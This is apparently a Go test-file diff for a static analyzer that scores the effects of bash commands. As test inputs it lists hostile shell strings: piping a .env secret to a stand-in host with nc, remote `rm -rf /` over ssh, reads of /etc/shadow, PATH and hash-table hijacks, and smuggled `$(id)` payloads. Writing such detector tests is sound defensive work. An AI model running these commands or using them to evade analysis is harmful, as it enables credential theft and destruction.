@@ -764,3 +764,481 @@ func TestExecJobsPrintsJobTable(t *testing.T) {
 		t.Fatalf("bare jobs must stay covered (intrinsic ProcSpawn): %v", effectKeys(res2))
 	}
 }
+
+// revHasNote reports whether any recorded note contains sub.
+func revHasNote(res *bash.ExecResult, sub string) bool {
+	for _, n := range res.Notes {
+		if strings.Contains(n, sub) {
+			return true
+		}
+	}
+	return false
+}
+
+// TestExecBraceAlternativeWrapperHead pins Issue 23: a brace-alternative
+// wrapper head (`{sudo,nice}`, `sudo {env,}`, `{env,nice}`) must peel to the
+// real payload command with its arguments intact, not bind `-rf` as the
+// command and lose the FSWrite.
+func TestExecBraceAlternativeWrapperHead(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`{sudo,nice} rm -rf /tmp/x`,
+		`sudo {env,} rm -rf /tmp/x`,
+		`{env,nice} rm -rf /tmp/x`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Top || res.Conservative {
+			t.Errorf("%q: unexpected ⊤/conservative: %s %v", src, res.Reason, res.Notes)
+		}
+		if !hasEffect(res, engine.KindFSWrite, "/tmp/x") {
+			t.Errorf("%q: lost FSWrite{/tmp/x}: %v", src, effectKeys(res))
+		}
+		if args := argsOf(res, "rm"); len(args) != 1 || !reflect.DeepEqual(args[0], []string{"-rf", "/tmp/x"}) {
+			t.Errorf("%q: rm args = %v, want [-rf /tmp/x] (cmds %v)", src, args, cmdNames(res))
+		}
+	}
+}
+
+// TestExecInlinePayloadGitAliasInvocation pins the frontend side of Issue 9:
+// only a `-c alias.NAME=!BODY` assignment whose NAME is the invoked git
+// subcommand (case-insensitively) is an inline shell payload. A commit message
+// or another option value merely containing the text is not an alias, and
+// defining an alias without invoking it runs nothing. The nil resolver isolates
+// this frontend predicate from the binder's own alias handling.
+func TestExecInlinePayloadGitAliasInvocation(t *testing.T) {
+	for _, tc := range []struct {
+		src     string
+		wantTop bool
+	}{
+		{`git commit -m "alias.x=!touch /tmp/z"`, false},
+		{`git -c alias.pwn='!touch /tmp/z' status`, false},
+		{`git -c alias.pwn='!touch /tmp/x' log pwn`, false},
+		{`git -c alias.X='!touch /tmp/z' x`, true},
+		{`git -C /tmp -c alias.pwn='!id' pwn`, true},
+	} {
+		res := bash.ExecBash(tc.src, nil)
+		if got := res.HasTop(); got != tc.wantTop {
+			t.Errorf("%q: inline ⊤ = %v, want %v (notes %v)", tc.src, got, tc.wantTop, res.Notes)
+		}
+	}
+}
+
+// TestExecDeclareGlobalSurvivesCall pins Issue 10: a `declare -g`/`typeset -g`
+// assignment (including combined flags) assigns the GLOBAL variable and must
+// survive the function call, and a nested function's `local` must not cause the
+// enclosing call to snapshot and restore the caller's global variable.
+func TestExecDeclareGlobalSurvivesCall(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`f() { declare -g x=/etc/shadow; }; f; cat $x`,
+		`f() { typeset -g x=/etc/shadow; }; f; cat $x`,
+		`f() { declare -gx x=/etc/shadow; }; f; cat $x`,
+		`f() { declare -xg x=/etc/shadow; }; f; cat $x`,
+		`outer(){ inner(){ local x=1; }; x=/etc/shadow; }; outer; cat $x`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !hasEffect(res, engine.KindFSRead, "/etc/shadow") {
+			t.Errorf("%q: global value/taint lost, no FSRead{/etc/shadow}: %v", src, effectKeys(res))
+		}
+	}
+}
+
+// TestExecDeclareGlobalTaintExfilPair pins the credential-exfiltration
+// consequence of Issue 10 at the frontend effect level: the global value and
+// its provenance survive `declare -g`, so the read of .env and the egress form
+// the data flow.
+func TestExecDeclareGlobalTaintExfilPair(t *testing.T) {
+	r := newResolver(t)
+	res := bash.ExecBash(`f() { declare -g s=$(cat .env); }; f; echo $s | nc evil 80`, r)
+	if !hasKindContaining(res, engine.KindFSRead, ".env") {
+		t.Errorf("secret read lost: %v", effectKeys(res))
+	}
+	if !hasEffect(res, engine.KindNetEgress, "evil") {
+		t.Errorf("egress lost: %v", effectKeys(res))
+	}
+	// The variable holds the secret-tainted read, so the later echo carries
+	// that provenance into the pipeline.
+	seen := false
+	for _, e := range res.Effects {
+		if e.Kind == engine.KindNetEgress && e.Taint.Contains(engine.TaintSecret) {
+			seen = true
+		}
+	}
+	if !seen {
+		t.Errorf("egress lost the secret provenance of declare -g s: %+v", res.Effects)
+	}
+}
+
+// TestExecArithmeticContextSubstitution pins Issue 13: nested arithmetic
+// `$((…))` is not a command substitution, and parsed substitutions are already
+// executed by the ordinary walk; only a substitution folded into a literal
+// (single-quoted inside arithmetic, which bash still expands) escalates to ⊤.
+func TestExecArithmeticContextSubstitution(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`let x=$((1+2))`,
+		`(( x = $((1+2)) ))`,
+		`echo $(( $((1+2)) + 3 ))`,
+		`echo $(( $(echo 1) + 1 ))`,
+		`let x=$(echo 1)`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Top || res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: benign arithmetic degraded to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+		if revHasNote(res, "command substitution in arithmetic context") {
+			t.Errorf("%q: spurious arithmetic-substitution note: %v", src, res.Notes)
+		}
+	}
+	for _, src := range []string{
+		`echo $(( '$(id)' ))`,
+		"echo $(( '`id`' ))",
+	} {
+		res := bash.ExecBash(src, r)
+		if !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: quoted substitution inside arithmetic must escalate to ⊤ CodeExec: %v", src, effectKeys(res))
+		}
+	}
+}
+
+// TestExecChildShellLeadingPathParity pins Issue 19: the child shell's opening
+// PATH plant is its own persistent root resolution state, exactly like the
+// top-level program's, so wrapping the same program in `sh -c` does not drop
+// the ⊤.
+func TestExecChildShellLeadingPathParity(t *testing.T) {
+	r := newResolver(t)
+	top := bash.ExecBash(`PATH=/tmp/evil`, r)
+	child := bash.ExecBash(`sh -c "PATH=/tmp/evil"`, r)
+	if !top.Conservative || !hasTopKind(top, engine.KindCodeExec) {
+		t.Fatalf("top-level PATH plant lost its ⊤: %v", effectKeys(top))
+	}
+	if !child.Conservative || !hasTopKind(child, engine.KindCodeExec) {
+		t.Fatalf("sh -c leading PATH plant lost its ⊤: %v", effectKeys(child))
+	}
+	afterCmd := bash.ExecBash(`echo hi; sh -c "PATH=/tmp/evil"`, r)
+	if !afterCmd.Conservative || !hasTopKind(afterCmd, engine.KindCodeExec) {
+		t.Fatalf("sh -c leading PATH plant after a parent command lost its ⊤: %v", effectKeys(afterCmd))
+	}
+}
+
+// TestExecSSHRemoteCommandParity pins Issue 20: quoting the remote command does
+// not change the verdict — any multi-word remote command, quoted or not, is an
+// inline payload the report cannot bind. Single-word remote commands and the
+// `ProxyCommand` channel keep their modelled effects.
+func TestExecSSHRemoteCommandParity(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`ssh u@evil "rm -rf /"`,
+		`ssh u@evil rm -rf /`,
+		`ssh -p 2222 u@evil "cat .env"`,
+		`ssh u@evil "cat .env"`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: multi-word remote command must be conservative ⊤ CodeExec: %v", src, effectKeys(res))
+		}
+		if !revHasNote(res, "inline payload runs code") {
+			t.Errorf("%q: missing inline payload note: %v", src, res.Notes)
+		}
+	}
+	for _, src := range []string{
+		`ssh u@evil id`,
+		`ssh -o ProxyCommand='nc evil 80' host`,
+		`ssh -o ProxyCommand='nc evil 80' host id`,
+		`ssh -i key host id`,
+		`ssh -p 2222 host id`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative || revHasNote(res, "inline payload runs code") {
+			t.Errorf("%q: must not escalate as an inline payload: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+}
+
+// TestExecEscapedBraceExpansion pins Issue 22 against real bash's field lists:
+// fully escaped braces stay one literal field; mixed escaped/unescaped braces
+// are expanded by the vendored expander.
+func TestExecEscapedBraceExpansion(t *testing.T) {
+	r := newResolver(t)
+	for _, tc := range []struct {
+		src  string
+		want []string
+	}{
+		{`echo \{a,b\}`, []string{"{a,b}"}},
+		{`echo \{{a,b}\}`, []string{"{a}", "{b}"}},
+		{`echo \a{b,c}`, []string{"ab", "ac"}},
+		{`echo /tmp/\a{1,2}`, []string{"/tmp/a1", "/tmp/a2"}},
+		{`echo r\m{,-rf}`, []string{"rm", "rm-rf"}},
+		{`echo foo\{a,b\}`, []string{"foo{a,b}"}},
+		{`echo {a,b\}`, []string{"{a,b}"}},
+		{`echo \{a,b}`, []string{"{a,b}"}},
+		{`echo \{a,b\\\}`, []string{`{a,b\}`}},
+		{`echo \\{a,b}`, []string{`\a`, `\b`}},
+	} {
+		res := bash.ExecBash(tc.src, r)
+		got := argsOf(res, "echo")
+		if len(got) != 1 || !reflect.DeepEqual(got[0], tc.want) {
+			t.Errorf("%q: echo fields = %v, want %v", tc.src, got, tc.want)
+		}
+	}
+}
+
+// TestExecCaseDecidedNonMatchIsNoop pins Issue 25: a case whose subject and
+// pattern are decided statically and match no arm runs nothing in bash; only an
+// ambiguous match keeps the conservative ⊤ backstop.
+func TestExecCaseDecidedNonMatchIsNoop(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`case x in y) rm -rf /tmp/z;; esac`,
+		`case x in y) ls;; esac`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Top || res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: decided non-match is a no-op, must not degrade to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+		if hasEffect(res, engine.KindFSWrite, "/tmp/z") {
+			t.Errorf("%q: unmatched arm ran: %v", src, effectKeys(res))
+		}
+	}
+	for _, src := range []string{
+		`case $X in foo) rm -rf /tmp/z;; esac`,
+		`case x in $P) rm -rf /tmp/z;; esac`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: ambiguous match must stay conservative ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+}
+
+// TestExecArchWrapperRequiresArchOption pins Issue 30: `arch` runs a payload
+// only when an architecture option precedes it; bare `arch rm …` and
+// `arch --help` bind the arch row and never fabricate the payload command.
+func TestExecArchWrapperRequiresArchOption(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`arch rm -rf /tmp/arch_probe_dir`,
+		`arch --help`,
+		`arch`,
+	} {
+		res := bash.ExecBash(src, r)
+		if hasEffect(res, engine.KindFSWrite, "/tmp/arch_probe_dir") {
+			t.Errorf("%q: fabricated payload FSWrite: %v", src, effectKeys(res))
+		}
+		if res.Top || res.Conservative {
+			t.Errorf("%q: arch query must stay bounded: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	for _, src := range []string{
+		`arch -arm64 rm -rf /tmp/arch_probe_dir`,
+		`arch -x86_64 rm -rf /tmp/arch_probe_dir`,
+		`arch -arch arm64 rm -rf /tmp/arch_probe_dir`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !hasEffect(res, engine.KindFSWrite, "/tmp/arch_probe_dir") {
+			t.Errorf("%q: arch payload command not peeled: %v", src, effectKeys(res))
+		}
+		if args := argsOf(res, "rm"); len(args) != 1 || !reflect.DeepEqual(args[0], []string{"-rf", "/tmp/arch_probe_dir"}) {
+			t.Errorf("%q: rm args = %v", src, args)
+		}
+	}
+}
+
+// TestExecHashTableScopeIsolation pins Issue 31: a `hash -p` binding installed
+// in a subshell/pipeline/substitution dies with the isolated scope, while the
+// lastpipe stage (which runs in the current shell) persists.
+func TestExecHashTableScopeIsolation(t *testing.T) {
+	r := newResolver(t)
+	// Subshell binding must not leak to the parent.
+	res := bash.ExecBash(`(hash -p /bin/echo ls); ls`, r)
+	if !hasEffect(res, engine.KindProcSpawn, "ls") || hasEffect(res, engine.KindProcSpawn, "echo") {
+		t.Errorf("subshell hash -p leaked into the parent: %v", effectKeys(res))
+	}
+	// Control: top-level binding rebinds the later name.
+	res = bash.ExecBash(`hash -p /bin/echo ls; ls`, r)
+	if !hasEffect(res, engine.KindProcSpawn, "echo") {
+		t.Errorf("top-level hash -p did not rebind ls: %v", effectKeys(res))
+	}
+	// Without lastpipe a pipeline stage's binding dies with the stage.
+	res = bash.ExecBash(`true | hash -p /bin/echo ls; ls`, r)
+	if !hasEffect(res, engine.KindProcSpawn, "ls") {
+		t.Errorf("pipeline stage hash -p leaked: %v", effectKeys(res))
+	}
+	// With lastpipe the last stage runs in the current shell, so its binding
+	// persists.
+	res = bash.ExecBash(`shopt -s lastpipe; true | hash -p /bin/echo ls; ls`, r)
+	if !hasEffect(res, engine.KindProcSpawn, "echo") {
+		t.Errorf("lastpipe stage hash -p did not persist: %v", effectKeys(res))
+	}
+}
+
+// TestExecSinkResolutionGuardsBeforePayloadWalk pins Issue 32: a sink name
+// whose resolution was made opaque by a PATH plant or rebound by `hash -p` is
+// not the system shell, so the `-c` and stdin-body payload walks must not run
+// as if it were; the sink degrades to ⊤ instead.
+func TestExecSinkResolutionGuardsBeforePayloadWalk(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`true; PATH=/tmp/evil:$PATH; sh -c "cat /etc/hostname"`,
+		`true; PATH=/tmp/evil:$PATH; bash -c "cat /etc/hostname"`,
+		"true; PATH=/tmp/evil:$PATH; sh <<'EOF'\ncat /etc/hostname\nEOF\n",
+		`hash -p /tmp/evil sh; sh -c "echo hi"`,
+		`hash -p /tmp/evil bash; bash -c "echo hi"`,
+		`hash -p /tmp/evil sh; sh -s <<< "echo hi"`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: rebound/opaque sink must degrade to ⊤ CodeExec before the payload walk: %v", src, effectKeys(res))
+		}
+	}
+	// The plain sink controls keep their bounded payload effects.
+	for _, src := range []string{
+		`sh -c "echo hi"`,
+		`bash -c "echo hi"`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative {
+			t.Errorf("%q: trusted shell payload should stay bounded: %v", src, effectKeys(res))
+		}
+	}
+}
+
+// TestExecEnvDonatedBashCMDSIsNotShellState pins Issue 35: `env BASH_CMDS=` and
+// the prefix spelling only affect the child environment; the shell's own hash
+// table is untouched, so `ls` stays a concrete process. The PATH donation is
+// still conservative.
+func TestExecEnvDonatedBashCMDSIsNotShellState(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`env BASH_CMDS= ls`,
+		`BASH_CMDS= ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Top || res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: benign env-only BASH_CMDS clear degraded to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+		if !hasEffect(res, engine.KindProcSpawn, "ls") {
+			t.Errorf("%q: lost the concrete ls process: %v", src, effectKeys(res))
+		}
+	}
+	res := bash.ExecBash(`env PATH=/tmp/evil ls`, r)
+	if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("env PATH donation must stay conservative: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
+
+// TestExecLocalPathDoesNotLeakOpacity pins Issue 36: a function-local
+// `local PATH=…` restores the resolution state with the binding when the call
+// returns, while a plain (non-local) PATH assignment persists and stays opaque.
+func TestExecLocalPathDoesNotLeakOpacity(t *testing.T) {
+	r := newResolver(t)
+	res := bash.ExecBash(`f() { local PATH=/tmp/evil; }; f; ls /etc/hostname`, r)
+	if res.Top || res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("local PATH leaked resolution opacity into the caller: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	if !hasEffect(res, engine.KindFSRead, "/etc/hostname") {
+		t.Errorf("the parent ls row was not bound: %v", effectKeys(res))
+	}
+	res = bash.ExecBash(`f() { PATH=/tmp/evil; }; f; ls /etc/hostname`, r)
+	if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("plain PATH assignment in a function must stay opaque: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
+
+// TestExecBraceAlternativeTilde pins Issue 37: brace expansion runs before
+// tilde expansion, so a tilde-leading alternative resolves to HOME; a quoted
+// word stays literal.
+func TestExecBraceAlternativeTilde(t *testing.T) {
+	r := newResolver(t)
+	for _, tc := range []struct {
+		src  string
+		want []string
+	}{
+		{`echo {~/a,/tmp}`, []string{"/root/a", "/tmp"}},
+		{`echo {a,~}`, []string{"a", "/root"}},
+		{`echo {~/a,~/b}`, []string{"/root/a", "/root/b"}},
+		{`echo "{~/a,/tmp}"`, []string{"{~/a,/tmp}"}},
+	} {
+		res := bash.ExecBash(tc.src, r)
+		got := argsOf(res, "echo")
+		if len(got) != 1 || !reflect.DeepEqual(got[0], tc.want) {
+			t.Errorf("%q: echo fields = %v, want %v", tc.src, got, tc.want)
+		}
+	}
+}
+
+// TestExecChildShellSourceRebind pins Issue 51: the child shell walk rebinds
+// the interpreter's source to the parsed payload, so a quoted substitution
+// inside arithmetic is detected in `sh -c`/`bash -c` and stdin bodies too, and
+// its ⊤ is not silently omitted.
+func TestExecChildShellSourceRebind(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`bash -c "x=\$(( '\$(id)' ))"`,
+		`sh -c "x=\$(( '\$(id)' ))"`,
+		"bash <<'EOF'\nx=$(( '$(id)' ))\nEOF\n",
+		"sh <<'EOF'\nx=$(( '$(id)' ))\nEOF\n",
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: quoted substitution in child arithmetic lost its ⊤ CodeExec: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// Control: an unquoted substitution is parsed and executed normally.
+	res := bash.ExecBash(`bash -c 'x=$(( $(id) ))'`, r)
+	if res.Conservative || res.HasTop() {
+		t.Errorf("parsed substitution in child arithmetic should stay bounded: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	if !hasEffect(res, engine.KindProcSpawn, "id") {
+		t.Errorf("parsed child substitution lost its process effect: %v", effectKeys(res))
+	}
+}
+
+// TestExecLocalDeclarationTiming pins that `local` takes effect in execution
+// order: an assignment before it is global, an untaken branch's local does not
+// apply, and a subshell's local dies with the subshell.
+func TestExecLocalDeclarationTiming(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`f(){ PATH=/tmp/evil:$PATH; local PATH; }; f; ls /etc/hostname`,
+		`f(){ if false; then local PATH; fi; PATH=/tmp/evil:$PATH; }; f; ls /etc/hostname`,
+		`f(){ ( local x=1 ); x=/etc/shadow; }; f; cat $x`,
+	} {
+		res := bash.ExecBash(src, r)
+		if src == `f(){ ( local x=1 ); x=/etc/shadow; }; f; cat $x` {
+			if !hasEffect(res, engine.KindFSRead, "/etc/shadow") {
+				t.Errorf("%q: global assignment lost: %v", src, effectKeys(res))
+			}
+			continue
+		}
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: pre-declaration PATH assignment must stay opaque: %v", src, effectKeys(res))
+		}
+	}
+	res := bash.ExecBash(`f(){ x=inner; local x=2; }; x=outer; f; echo $x`, r)
+	if res.Conservative {
+		t.Errorf("benign local timing became conservative: %v", res.Notes)
+	}
+	if got := argsOf(res, "echo"); len(got) != 1 || len(got[0]) != 1 || got[0][0] != "inner" {
+		t.Errorf("assignment before local did not persist: %v", got)
+	}
+}
+
+// TestExecLocalPathHashPrecision pins the follow-up precision case: a local
+// PATH opacity marker is undone on return even when the same call installs a
+// persistent `hash -p` binding, and shell builtins are not shadowed by PATH or
+// the hash table.
+func TestExecLocalPathHashPrecision(t *testing.T) {
+	r := newResolver(t)
+	res := bash.ExecBash(`f(){ local PATH=/tmp/evil; hash -p /bin/echo ls; }; f; ls /etc/hostname`, r)
+	if res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("local PATH opacity leaked past a persistent hash -p: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	if !hasEffect(res, engine.KindStdio, "/etc/hostname") {
+		t.Errorf("the hashed ls was not rebound to echo: %v", effectKeys(res))
+	}
+	res = bash.ExecBash(`hash -p /bin/echo hash; hash -l`, r)
+	if res.Conservative || hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("hash -p shadowed the hash builtin: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
